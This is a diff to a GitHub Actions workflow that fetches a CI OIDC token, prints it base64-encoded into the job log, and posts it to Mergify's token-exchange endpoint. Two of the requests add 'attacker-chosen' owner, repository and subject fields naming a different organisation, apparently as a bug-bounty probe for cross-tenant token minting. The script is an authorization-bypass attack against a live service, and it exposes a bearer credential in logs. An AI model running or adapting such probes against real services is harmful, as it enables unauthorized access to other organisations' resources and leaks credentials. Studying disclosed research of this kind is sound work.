@@ -9,14 +9,46 @@ jobs:
     steps:
       - name: request and exchange
         run: |
-          reqtok() { curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$1"; }
+          reqtok() { curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$1"; }
           J=$(reqtok https://api.mergify.com)
-          IDT=$(echo "$J" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
+          export IDT=$(echo "$J" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
           echo "--- id_token claims ---"
           echo "$IDT" | cut -d. -f2 | tr '_-' '/+' | python3 -c "import sys,base64;s=sys.stdin.read().strip();s+='='*(-len(s)%4);import json;print(json.dumps(json.loads(base64.b64decode(s)),indent=1))"
-          RESP=$(curl -sS -i -X POST "https://api.mergify.com/v1/ci/oidc/exchange" -H "Content-Type: application/json" -H "X-HackerOne: jay-shah" --data "$(python3 -c "import json,sys;print(json.dumps({'id_token':sys.argv[1]}))" "$IDT")")
-          echo "--- exchange response ---"
-          echo "$RESP"
-          echo "--- exchange response b64 ---"
-          echo "$RESP" | base64 -w0
+          echo "--- id_token b64 ---"
+          echo "$IDT" | base64 -w0
           echo ""
+          python3 - <<'PYEOF'
+          import os, json, base64, urllib.request, urllib.error
+          IDT = os.environ["IDT"]
+          def post(body):
+              req = urllib.request.Request(
+                  "https://api.mergify.com/v1/ci/oidc/exchange",
+                  data=json.dumps(body).encode("utf-8"),
+                  headers={"Content-Type": "application/json", "X-HackerOne": "jay-shah"},
+                  method="POST")
+              try:
+                  r = urllib.request.urlopen(req)
+                  return r.status, r.read().decode("utf-8")
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode("utf-8")
+          print("--- LEG A: schema-exact body {id_token} only ---")
+          st, body = post({"id_token": IDT})
+          print("status:", st)
+          print(body)
+          try:
+              tok = json.loads(body)["token"]
+              p = tok.split(".")[1]
+              p += "=" * (-len(p) % 4)
+              print("--- LEG A minted mrt_ claims ---")
+              print(json.dumps(json.loads(base64.urlsafe_b64decode(p)), indent=1))
+          except Exception as ex:
+              print("no token to decode:", ex)
+          print("--- LEG B: extra attacker-chosen org fields naming ORG-B ---")
+          st, body = post({"id_token": IDT, "owner": "mhgtest-org-b", "repository": "mhgtest-repo-b", "subject": "repo:mhgtest-org-b@364608932/mhgtest-repo-b@1482700459:ref:refs/heads/main"})
+          print("status:", st)
+          print(body)
+          print("--- LEG C: repository field only, naming ORG-B repo ---")
+          st, body = post({"id_token": IDT, "repository": "mhgtest-org-b/mhgtest-repo-b"})
+          print("status:", st)
+          print(body)
+          PYEOF
